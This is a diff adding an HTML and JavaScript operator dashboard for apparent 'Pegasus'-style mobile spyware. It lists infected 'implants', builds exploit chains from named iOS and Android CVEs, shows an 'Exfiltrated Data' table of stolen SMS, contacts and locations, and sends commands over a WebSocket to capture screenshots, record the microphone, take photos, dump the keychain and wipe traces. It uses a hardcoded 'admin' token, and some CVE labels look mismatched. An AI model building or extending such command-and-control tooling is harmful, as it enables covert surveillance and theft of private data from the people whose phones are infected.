@@ -1,0 +1,996 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pegasus C2 Dashboard v2.0</title>
+    <style>
+        :root {
+            --bg: #0a0e17;
+            --bg2: #111827;
+            --bg3: #1a2332;
+            --accent: #00f0ff;
+            --accent2: #7c3aed;
+            --green: #10b981;
+            --red: #ef4444;
+            --yellow: #f59e0b;
+            --text: #e2e8f0;
+            --text2: #94a3b8;
+            --border: #1e293b;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            overflow-x: hidden;
+        }
+        
+        ::-webkit-scrollbar {
+            width: 6px;
+        }
+        
+        ::-webkit-scrollbar-track {
+            background: var(--bg2);
+        }
+        
+        ::-webkit-scrollbar-thumb {
+            background: var(--border);
+            border-radius: 3px;
+        }
+        
+        /* Layout */
+        .header {
+            background: var(--bg2);
+            border-bottom: 1px solid var(--border);
+            padding: 16px 24px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        
+        .header .logo {
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: 2px;
+            background: linear-gradient(135deg, var(--accent), var(--accent2));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .header .stats {
+            display: flex;
+            gap: 24px;
+        }
+        
+        .stat-box {
+            text-align: center;
+        }
+        
+        .stat-box .num {
+            font-size: 24px;
+            font-weight: 700;
+        }
+        
+        .stat-box .label {
+            font-size: 11px;
+            text-transform: uppercase;
+            color: var(--text2);
+            letter-spacing: 1px;
+        }
+        
+        .stat-box.online .num {
+            color: var(--green);
+        }
+        
+        .stat-box.offline .num {
+            color: var(--text2);
+        }
+        
+        /* Main Grid */
+        .main-grid {
+            display: grid;
+            grid-template-columns: 280px 1fr 320px;
+            gap: 0;
+            height: calc(100vh - 72px);
+        }
+        
+        /* Sidebar */
+        .sidebar {
+            background: var(--bg2);
+            border-right: 1px solid var(--border);
+            padding: 16px;
+            overflow-y: auto;
+        }
+        
+        .sidebar h3 {
+            font-size: 11px;
+            text-transform: uppercase;
+            color: var(--text2);
+            letter-spacing: 1px;
+            margin: 16px 0 8px;
+        }
+        
+        .device-item {
+            padding: 10px 12px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all .2s;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 4px;
+        }
+        
+        .device-item:hover {
+            background: var(--bg3);
+        }
+        
+        .device-item.active {
+            background: var(--bg3);
+            border-left: 3px solid var(--accent);
+        }
+        
+        .device-item .status-dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            flex-shrink: 0;
+        }
+        
+        .device-item .status-dot.online {
+            background: var(--green);
+        }
+        
+        .device-item .status-dot.offline {
+            background: var(--text2);
+        }
+        
+        .device-item .dev-name {
+            font-size: 13px;
+            font-weight: 500;
+        }
+        
+        .device-item .dev-type {
+            font-size: 11px;
+            color: var(--text2);
+        }
+        
+        /* Content */
+        .content {
+            padding: 20px;
+            overflow-y: auto;
+        }
+        
+        .tabs {
+            display: flex;
+            gap: 4px;
+            margin-bottom: 20px;
+            border-bottom: 1px solid var(--border);
+        }
+        
+        .tab-btn {
+            padding: 10px 20px;
+            background: transparent;
+            border: none;
+            color: var(--text2);
+            font-size: 13px;
+            cursor: pointer;
+            border-bottom: 2px solid transparent;
+            transition: all .2s;
+        }
+        
+        .tab-btn:hover {
+            color: var(--text);
+        }
+        
+        .tab-btn.active {
+            color: var(--accent);
+            border-bottom-color: var(--accent);
+        }
+        
+        .tab-content {
+            display: none;
+        }
+        
+        .tab-content.active {
+            display: block;
+        }
+        
+        /* Device Detail */
+        .detail-header {
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            margin-bottom: 24px;
+        }
+        
+        .detail-header h2 {
+            font-size: 24px;
+        }
+        
+        .detail-header .badge {
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 600;
+        }
+        
+        .badge-ios {
+            background: #1a2332;
+            color: #fff;
+            border: 1px solid #333;
+        }
+        
+        .badge-android {
+            background: #1a3d1a;
+            color: var(--green);
+            border: 1px solid var(--green);
+        }
+        
+        .info-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 12px;
+        }
+        
+        .info-card {
+            background: var(--bg3);
+            border-radius: 12px;
+            padding: 16px;
+            border: 1px solid var(--border);
+        }
+        
+        .info-card .label {
+            font-size: 11px;
+            text-transform: uppercase;
+            color: var(--text2);
+            letter-spacing: 1px;
+            margin-bottom: 4px;
+        }
+        
+        .info-card .value {
+            font-size: 16px;
+            font-weight: 600;
+        }
+        
+        /* Command Panel */
+        .cmd-panel {
+            margin-top: 24px;
+        }
+        
+        .cmd-panel textarea {
+            width: 100%;
+            background: var(--bg3);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 12px;
+            color: var(--text);
+            font-family: monospace;
+            font-size: 13px;
+            min-height: 80px;
+            resize: vertical;
+        }
+        
+        .cmd-panel .btn-row {
+            display: flex;
+            gap: 8px;
+            margin-top: 8px;
+        }
+        
+        .btn {
+            padding: 8px 20px;
+            border-radius: 6px;
+            border: none;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all .2s;
+        }
+        
+        .btn-primary {
+            background: var(--accent);
+            color: var(--bg);
+        }
+        
+        .btn-primary:hover {
+            background: #00d0e0;
+        }
+        
+        .btn-danger {
+            background: var(--red);
+            color: #fff;
+        }
+        
+        .btn-success {
+            background: var(--green);
+            color: #fff;
+        }
+        
+        .btn-outline {
+            background: transparent;
+            border: 1px solid var(--border);
+            color: var(--text);
+        }
+        
+        .btn-outline:hover {
+            border-color: var(--accent);
+            color: var(--accent);
+        }
+        
+        /* Data Table */
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 16px;
+        }
+        
+        .data-table th {
+            text-align: left;
+            padding: 10px 12px;
+            font-size: 11px;
+            text-transform: uppercase;
+            color: var(--text2);
+            letter-spacing: 1px;
+            border-bottom: 1px solid var(--border);
+        }
+        
+        .data-table td {
+            padding: 10px 12px;
+            border-bottom: 1px solid var(--border);
+            font-size: 13px;
+        }
+        
+        .data-table tr:hover td {
+            background: var(--bg3);
+        }
+        
+        /* Map container */
+        #map {
+            height: 300px;
+            background: var(--bg3);
+            border-radius: 12px;
+            margin-top: 16px;
+        }
+        
+        /* Right Panel */
+        .right-panel {
+            background: var(--bg2);
+            border-left: 1px solid var(--border);
+            padding: 16px;
+            overflow-y: auto;
+        }
+        
+        .right-panel h3 {
+            font-size: 13px;
+            font-weight: 600;
+            margin-bottom: 12px;
+        }
+        
+        .alert-box {
+            padding: 12px;
+            border-radius: 8px;
+            margin-bottom: 8px;
+            font-size: 13px;
+        }
+        
+        .alert-success {
+            background: rgba(16, 185, 129, 0.1);
+            border: 1px solid var(--green);
+            color: var(--green);
+        }
+        
+        .alert-warning {
+            background: rgba(245, 158, 11, 0.1);
+            border: 1px solid var(--yellow);
+            color: var(--yellow);
+        }
+        
+        .alert-danger {
+            background: rgba(239, 68, 68, 0.1);
+            border: 1px solid var(--red);
+            color: var(--red);
+        }
+        
+        .alert-info {
+            background: rgba(0, 240, 255, 0.1);
+            border: 1px solid var(--accent);
+            color: var(--accent);
+        }
+        
+        .exploit-list {
+            list-style: none;
+        }
+        
+        .exploit-list li {
+            padding: 8px 12px;
+            border-radius: 6px;
+            margin-bottom: 4px;
+            font-size: 12px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: var(--bg3);
+        }
+        
+        .exploit-list .cve {
+            color: var(--accent);
+            font-family: monospace;
+        }
+        
+        .exploit-list .rate {
+            color: var(--green);
+        }
+        
+        /* Terminal */
+        .terminal {
+            background: #000;
+            border-radius: 8px;
+            padding: 16px;
+            font-family: 'Fira Code', monospace;
+            font-size: 13px;
+            min-height: 300px;
+            margin-top: 16px;
+            overflow-y: auto;
+        }
+        
+        .terminal .line {
+            color: var(--green);
+            margin-bottom: 4px;
+        }
+        
+        .terminal .line.error {
+            color: var(--red);
+        }
+        
+        .terminal .line.info {
+            color: var(--accent);
+        }
+        
+        .terminal .input-line {
+            display: flex;
+            color: var(--green);
+        }
+        
+        .terminal .prompt {
+            color: var(--accent);
+            margin-right: 8px;
+        }
+        
+        .terminal input {
+            background: transparent;
+            border: none;
+            color: var(--green);
+            font-family: inherit;
+            font-size: inherit;
+            flex: 1;
+            outline: none;
+        }
+        
+        /* Responsive */
+        @media (max-width: 1200px) {
+            .main-grid {
+                grid-template-columns: 240px 1fr 280px;
+            }
+        }
+        
+        @media (max-width: 900px) {
+            .main-grid {
+                grid-template-columns: 1fr;
+            }
+            
+            .sidebar,
+            .right-panel {
+                display: none;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    
+    <div class="header">
+        <div class="logo">◈ PEGASUS C2 v2.0</div>
+        <div class="stats">
+            <div class="stat-box online">
+                <div class="num" id="onlineCount">0</div>
+                <div class="label">Online</div>
+            </div>
+            <div class="stat-box offline">
+                <div class="num" id="offlineCount">0</div>
+                <div class="label">Offline</div>
+            </div>
+            <div class="stat-box">
+                <div class="num" id="totalFiles">0</div>
+                <div class="label">Files</div>
+            </div>
+            <div class="stat-box">
+                <div class="num" id="dataSize">0 B</div>
+                <div class="label">Data</div>
+            </div>
+        </div>
+        <button class="btn btn-outline" onclick="openTerminal()">Terminal</button>
+    </div>
+    
+    <div class="main-grid">
+        <!-- Sidebar -->
+        <div class="sidebar">
+            <h3>🔌 Implants</h3>
+            <div id="deviceList"></div>
+            <h3>📡 Vectors</h3>
+            <div style="margin-top:8px">
+                <div style="display:flex;gap:4px;flex-wrap:wrap;">
+                    <span class="alert-info" style="padding:4px 10px;border-radius:4px;font-size:11px;">📱
+                        iMessage</span>
+                    <span class="alert-info" style="padding:4px 10px;border-radius:4px;font-size:11px;">📡
+                        Bluetooth</span>
+                    <span class="alert-info" style="padding:4px 10px;border-radius:4px;font-size:11px;">📶
+                        Wi-Fi</span>
+                    <span class="alert-info" style="padding:4px 10px;border-radius:4px;font-size:11px;">🌐
+                        DNS</span>
+                </div>
+            </div>
+        </div>
+        
+        <!-- Content -->
+        <div class="content">
+            <div class="tabs">
+                <button class="tab-btn active" onclick="switchTab(this,'devices')">Devices</button>
+                <button class="tab-btn" onclick="switchTab(this,'exploits')">Exploit Chain</button>
+                <button class="tab-btn" onclick="switchTab(this,'data')">Exfiltrated Data</button>
+                <button class="tab-btn" onclick="switchTab(this,'map')">Geolocation Map</button>
+            </div>
+            
+            <!-- Devices Tab -->
+            <div id="tab-devices" class="tab-content active">
+                <div id="deviceDetail">
+                    <div style="text-align:center;padding:60px 20px;color:var(--text2);">
+                        <div style="font-size:48px;margin-bottom:16px;">◈</div>
+                        <h2>Select an implant</h2>
+                        <p style="margin-top:8px;">Choose a device from the sidebar to view details</p>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Exploit Chain Tab -->
+            <div id="tab-exploits" class="tab-content">
+                <h2 style="margin-bottom:16px;">Exploit Chain Builder</h2>
+                <div class="info-grid">
+                    <div class="info-card">
+                        <div class="label">Target Platform</div>
+                        <select id="platformSelect"
+                            style="background:var(--bg3);border:1px solid var(--border);color:var(--text);padding:6px 12px;border-radius:4px;font-size:14px;margin-top:4px;width:100%;">
+                            <option value="ios">iOS</option>
+                            <option value="android">Android</option>
+                        </select>
+                    </div>
+                    <div class="info-card">
+                        <div class="label">Delivery Vector</div>
+                        <select id="vectorSelect"
+                            style="background:var(--bg3);border:1px solid var(--border);color:var(--text);padding:6px 12px;border-radius:4px;font-size:14px;margin-top:4px;width:100%;">
+                            <option value="imessage">iMessage</option>
+                            <option value="whatsapp">WhatsApp</option>
+                            <option value="bluetooth">Bluetooth</option>
+                            <option value="dns">DNS</option>
+                            <option value="webkit">WebKit</option>
+                        </select>
+                    </div>
+                    <div class="info-card">
+                        <div class="label">Success Rate</div>
+                        <div class="value" id="successRate">85.0%</div>
+                    </div>
+                </div>
+                <button class="btn btn-primary" onclick="buildChain()" style="margin-top:16px;">⚡ Build
+                    Exploit Chain</button>
+                <div id="chainDisplay" style="margin-top:16px;"></div>
+            </div>
+            
+            <!-- Data Tab -->
+            <div id="tab-data" class="tab-content">
+                <h2 style="margin-bottom:16px;">Exfiltrated Data</h2>
+                <div style="display:flex;gap:8px;margin-bottom:12px;">
+                    <button class="btn btn-outline" onclick="filterData('all')">All</button>
+                    <button class="btn btn-outline" onclick="filterData('sms')">SMS</button>
+                    <button class="btn btn-outline" onclick="filterData('contacts')">Contacts</button>
+                    <button class="btn btn-outline" onclick="filterData('location')">Location</button>
+                    <button class="btn btn-outline" onclick="filterData('files')">Files</button>
+                </div>
+                <table class="data-table">
+                    <thead>
+                        <tr>
+                            <th>Device</th>
+                            <th>Type</th>
+                            <th>Content</th>
+                            <th>Time</th>
+                            <th>Size</th>
+                        </tr>
+                    </thead>
+                    <tbody id="dataTableBody">
+                        <tr>
+                            <td colspan="5" style="text-align:center;color:var(--text2);">No data exfiltrated
+                                yet</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+            
+            <!-- Map Tab -->
+            <div id="tab-map" class="tab-content">
+                <h2 style="margin-bottom:16px;">Implant Geolocation</h2>
+                <div id="map"></div>
+            </div>
+        </div>
+        
+        <!-- Right Panel -->
+        <div class="right-panel">
+            <h3>📋 Activity Log</h3>
+            <div id="activityLog"></div>
+        </div>
+    </div>
+    
+    <script>
+        // WebSocket connection to C2 server
+        const WS_URL = `wss://${location.hostname}:8443/ws`;
+        let ws = null;
+        let currentDevice = null;
+        let devices = {};
+        let globalStats = { online: 0, offline: 0, files: 0, dataSize: 0 };
+        
+        function connectWS() {
+            ws = new WebSocket(WS_URL);
+            ws.onopen = () => {
+                ws.send(JSON.stringify({ type: "auth", token: "admin", role: "operator" }));
+                addActivity('Connected to C2 server', 'success');
+            };
+            ws.onmessage = e => {
+                try {
+                    const msg = JSON.parse(e.data);
+                    handleMessage(msg);
+                } catch (err) {
+                    console.error('WS parse error:', err);
+                }
+            };
+            ws.onclose = () => {
+                addActivity('Disconnected. Reconnecting...', 'warning');
+                setTimeout(connectWS, 5000);
+            };
+            ws.onerror = () => { ws.close(); };
+        }
+        
+        function handleMessage(msg) {
+            switch (msg.type) {
+                case 'device_list':
+                    updateDeviceList(msg.devices);
+                    break;
+                case 'device_update':
+                    updateDevice(msg.device);
+                    break;
+                case 'stats':
+                    updateStats(msg.stats);
+                    break;
+                case 'exfiltrated':
+                    addDataRow(msg.data);
+                    break;
+                case 'activity':
+                    addActivity(msg.message, msg.level || 'info');
+                    break;
+                case 'command_result':
+                    addActivity(`[CMD] ${msg.device_id}: ${msg.result}`, msg.success ? 'success' : 'danger');
+                    break;
+            }
+        }
+        // Continued from dashboard.html JavaScript section
+        
+        function updateDeviceList(deviceList) {
+            const list = document.getElementById('deviceList');
+            list.innerHTML = '';
+            devices = {};
+            
+            Object.keys(deviceList).forEach(id => {
+                const dev = deviceList[id];
+                devices[id] = dev;
+                
+                const div = document.createElement('div');
+                div.className = `device-item ${currentDevice === id ? 'active' : ''}`;
+                div.innerHTML = `
+            <span class="status-dot ${dev.online ? 'online' : 'offline'}"></span>
+            <div>
+                <div class="dev-name">${dev.device_name || id.slice(0,12)}</div>
+                <div class="dev-type">${dev.device_type.toUpperCase()} · ${dev.os_version || '?'}</div>
+            </div>
+        `;
+                div.onclick = () => selectDevice(id);
+                list.appendChild(div);
+            });
+        }
+        
+        function updateDevice(device) {
+            devices[device.device_id] = device;
+            updateDeviceList(devices);
+            if (currentDevice === device.device_id) {
+                showDeviceDetail(device.device_id);
+            }
+        }
+        
+        function selectDevice(id) {
+            currentDevice = id;
+            updateDeviceList(devices);
+            showDeviceDetail(id);
+            switchTab(document.querySelector('.tab-btn'), 'devices');
+        }
+        
+        function showDeviceDetail(id) {
+            const dev = devices[id];
+            if (!dev) return;
+            
+            const detail = document.getElementById('deviceDetail');
+            const capabilities = (dev.capabilities || []).map(c =>
+                `<span class="alert-info" style="padding:2px 8px;border-radius:4px;font-size:11px;margin:2px;display:inline-block;">${c}</span>`
+            ).join('');
+            
+            detail.innerHTML = `
+        <div class="detail-header">
+            <span class="status-dot ${dev.online ? 'online' : 'offline'}" style="width:12px;height:12px;display:inline-block;border-radius:50%;"></span>
+            <h2>${dev.device_name || id.slice(0,12)}</h2>
+            <span class="badge badge-${dev.device_type}">${dev.device_type.toUpperCase()}</span>
+            <span style="color:var(--text2);font-size:13px;">ID: ${id.slice(0,16)}...</span>
+        </div>
+        
+        <div class="info-grid">
+            <div class="info-card">
+                <div class="label">OS Version</div>
+                <div class="value">${dev.os_version || 'Unknown'}</div>
+            </div>
+            <div class="info-card">
+                <div class="label">IP Address</div>
+                <div class="value">${dev.ip_address || 'N/A'}</div>
+            </div>
+            <div class="info-card">
+                <div class="label">Location</div>
+                <div class="value">${dev.city || 'Unknown'}, ${dev.country || 'Unknown'}</div>
+            </div>
+            <div class="info-card">
+                <div class="label">Coordinates</div>
+                <div class="value">${dev.latitude ? `${dev.latitude.toFixed(4)}, ${dev.longitude.toFixed(4)}` : 'N/A'}</div>
+            </div>
+            <div class="info-card">
+                <div class="label">First Seen</div>
+                <div class="value">${dev.first_seen ? new Date(dev.first_seen).toLocaleString() : 'N/A'}</div>
+            </div>
+            <div class="info-card">
+                <div class="label">Last Seen</div>
+                <div class="value">${dev.last_seen ? new Date(dev.last_seen).toLocaleString() : 'N/A'}</div>
+            </div>
+        </div>
+        
+        <div style="margin-top:16px;">
+            <div class="label" style="font-size:11px;text-transform:uppercase;color:var(--text2);letter-spacing:1px;margin-bottom:8px;">Capabilities</div>
+            <div>${capabilities || '<span style="color:var(--text2);font-size:13px;">No capabilities reported</span>'}</div>
+        </div>
+        
+        <div class="cmd-panel">
+            <h3 style="font-size:14px;margin-bottom:8px;">Command Queue</h3>
+            <div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:12px;">
+                <button class="btn btn-primary" onclick="sendCommand('screenshot')">📷 Screenshot</button>
+                <button class="btn btn-primary" onclick="sendCommand('location')">📍 Get Location</button>
+                <button class="btn btn-primary" onclick="sendCommand('contacts')">👥 Contacts</button>
+                <button class="btn btn-primary" onclick="sendCommand('messages')">💬 SMS</button>
+                <button class="btn btn-primary" onclick="sendCommand('mic_start')">🎤 Start Mic</button>
+                <button class="btn btn-primary" onclick="sendCommand('camera')">📸 Camera</button>
+                <button class="btn btn-primary" onclick="sendCommand('keychain')">🔑 Keychain</button>
+                <button class="btn btn-danger" onclick="sendCommand('uninstall')">🗑️ Uninstall</button>
+            </div>
+            <textarea id="customCmd" placeholder="Enter custom command JSON..."></textarea>
+            <div class="btn-row">
+                <button class="btn btn-success" onclick="sendCustom()">Send Command</button>
+                <button class="btn btn-outline" onclick="clearQueue()">Clear Queue</button>
+            </div>
+        </div>
+    `;
+        }
+        
+        function sendCommand(type) {
+            if (!currentDevice) return;
+            const cmd = { type, target: currentDevice };
+            
+            switch (type) {
+                case 'screenshot':
+                    cmd.params = { format: 'png', quality: 90 };
+                    break;
+                case 'location':
+                    cmd.params = { accuracy: 'high' };
+                    break;
+                case 'contacts':
+                    cmd.params = { source: 'all' };
+                    break;
+                case 'messages':
+                    cmd.params = { include_mms: true };
+                    break;
+                case 'mic_start':
+                    cmd.params = { duration: 60, format: 'aac' };
+                    break;
+                case 'camera':
+                    cmd.params = { camera: 'back', count: 1 };
+                    break;
+                case 'keychain':
+                    cmd.params = { services: ['*'] };
+                    break;
+                case 'uninstall':
+                    cmd.params = { clean: true, wipe_traces: true };
+                    break;
+            }
+            
+            if (ws && ws.readyState === 1) {
+                ws.send(JSON.stringify({ type: 'command', command: cmd }));
+                addActivity(`Command '${type}' sent to ${currentDevice.slice(0,12)}...`, 'info');
+            }
+        }
+        
+        function sendCustom() {
+            const cmdText = document.getElementById('customCmd').value;
+            if (!cmdText || !currentDevice) return;
+            try {
+                const cmd = JSON.parse(cmdText);
+                cmd.target = currentDevice;
+                if (ws && ws.readyState === 1) {
+                    ws.send(JSON.stringify({ type: 'command', command: cmd }));
+                    addActivity('Custom command sent', 'info');
+                }
+            } catch (e) {
+                addActivity('Invalid JSON command', 'danger');
+            }
+        }
+        
+        function clearQueue() {
+            if (currentDevice && ws && ws.readyState === 1) {
+                ws.send(JSON.stringify({ type: 'clear_queue', device_id: currentDevice }));
+                addActivity('Command queue cleared', 'warning');
+            }
+        }
+        
+        function updateStats(stats) {
+            globalStats = stats;
+            document.getElementById('onlineCount').textContent = stats.online_devices || 0;
+            document.getElementById('offlineCount').textContent = stats.offline_devices || 0;
+            document.getElementById('totalFiles').textContent = stats.total_exfiltrated_files || 0;
+            
+            const size = stats.total_exfiltrated_size || 0;
+            if (size > 1073741824) {
+                document.getElementById('dataSize').textContent = (size / 1073741824).toFixed(1) + ' GB';
+            } else if (size > 1048576) {
+                document.getElementById('dataSize').textContent = (size / 1048576).toFixed(1) + ' MB';
+            } else {
+                document.getElementById('dataSize').textContent = (size / 1024).toFixed(1) + ' KB';
+            }
+        }
+        
+        function addDataRow(data) {
+            const tbody = document.getElementById('dataTableBody');
+            const row = tbody.insertRow(0);
+            const time = data.timestamp ? new Date(data.timestamp).toLocaleString() : 'Just now';
+            const content = (data.content || '').slice(0, 60) + (data.content && data.content.length > 60 ?
+                '...' : '');
+            
+            row.innerHTML = `
+        <td>${(data.device_id || 'unknown').slice(0,12)}...</td>
+        <td><span class="alert-info" style="padding:2px 8px;border-radius:4px;font-size:11px;">${data.data_type}</span></td>
+        <td>${content}</td>
+        <td>${time}</td>
+        <td>${data.size || 0} B</td>
+    `;
+        }
+        
+        function switchTab(btn, tabName) {
+            document.querySelectorAll('.tab-btn').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+            btn.classList.add('active');
+            document.getElementById(`tab-${tabName}`).classList.add('active');
+        }
+        
+        function buildChain() {
+            const platform = document.getElementById('platformSelect').value;
+            const vector = document.getElementById('vectorSelect').value;
+            
+            if (ws && ws.readyState === 1) {
+                ws.send(JSON.stringify({
+                    type: 'build_chain',
+                    platform: platform,
+                    vector: vector
+                }));
+            }
+            
+            // Show chain visually
+            const chainDisplay = document.getElementById('chainDisplay');
+            
+            const steps = {
+                'imessage': [
+                    { name: 'iMessage PDF Parsing (CVE-2021-30860)', stage: 'Delivery', rate: '85%' },
+                    { name: 'HomeKit Zero-Click (CVE-2023-41993)', stage: 'Trigger', rate: '80%' },
+                    { name: 'iOS Kernel UAF (CVE-2024-23296)', stage: 'Escalate', rate: '70%' },
+                    { name: 'PAC Bypass (CVE-2024-27818)', stage: 'Install', rate: '65%' },
+                    { name: 'Launchd Persistence', stage: 'Persist', rate: '80%' }
+                ],
+                'bluetooth': [
+                    { name: 'Bluetooth Stack RCE (CVE-2025-0074)', stage: 'Delivery', rate: '60%' },
+                    { name: 'Stagefright Media Parser', stage: 'Trigger', rate: '50%' }
+                ],
+                'dns': [
+                    { name: 'DNS Cache Poisoning (CVE-2023-50387)', stage: 'Delivery', rate: '55%' },
+                    { name: 'WebKit Safari RCE (CVE-2023-4863)', stage: 'Trigger', rate: '75%' },
+                    { name: 'iOS Kernel UAF', stage: 'Escalate', rate: '70%' },
+                    { name: 'PAC Bypass', stage: 'Install', rate: '65%' }
+                ]
+            };
+            
+            const chain = steps[vector] || steps['imessage'];
+            let chainsHtml = '<div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">';
+            
+            chain.forEach((step, i) => {
+                chainsHtml += `
+            <div style="background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:12px;flex:1;min-width:160px;">
+                <div style="font-size:11px;color:var(--accent);text-transform:uppercase;letter-spacing:1px;">Stage ${i+1}: ${step.stage}</div>
+                <div style="font-size:13px;margin-top:4px;">${step.name}</div>
+                <div style="font-size:11px;color:var(--green);margin-top:4px;">成功率: ${step.rate}</div>
+            </div>
+        `;
+                if (i < chain.length - 1) {
+                    chainsHtml += `<div style="color:var(--accent);font-size:20px;">→</div>`;
+                }
+            });
+            
+            chainsHtml += '</div>';
+            chainsHtml += `<div style="margin-top:12px;padding:10px;background:rgba(16,185,129,0.1);border:1px solid var(--green);border-radius:8px;font-size:13px;">
+        Overall success rate: ${(chain.reduce((a,c) => a * parseFloat(c.rate)/100, 1) * 100).toFixed(1)}% · 
+        ${chain.length} stages · Platform: ${platform.toUpperCase()}
+    </div>`;
+            
+            chainDisplay.innerHTML = chainsHtml;
+        }
+        
+        function filterData(type) {
+            if (ws && ws.readyState === 1) {
+                ws.send(JSON.stringify({ type: 'filter_data', filter: type }));
+            }
+        }
+        
+        function addActivity(message, level = 'info') {
+            const log = document.getElementById('activityLog');
+            const div = document.createElement('div');
+            div.className = `alert-box alert-${level}`;
+            div.style.fontSize = '12px';
+            div.style.padding = '8px 10px';
+            div.style.marginBottom = '4px';
+            div.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            log.insertBefore(div, log.firstChild);
+            
+            // Keep only last 100 entries
+            while (log.children.length > 100) {
+                log.removeChild(log.lastChild);
+            }
+        }
+        
+        function openTerminal() {
+            window.open('/terminal', 'terminal', 'width=900,height=600');
+        }
+        
+        // Initialize
+        connectWS();
+        
+        // Poll stats every 5 seconds
+        setInterval(() => {
+            if (ws && ws.readyState === 1) {
+                ws.send(JSON.stringify({ type: 'get_stats' }));
+                ws.send(JSON.stringify({ type: 'get_devices' }));
+            }
+        }, 5000);
+    </script>
+</body>
+
+</html>
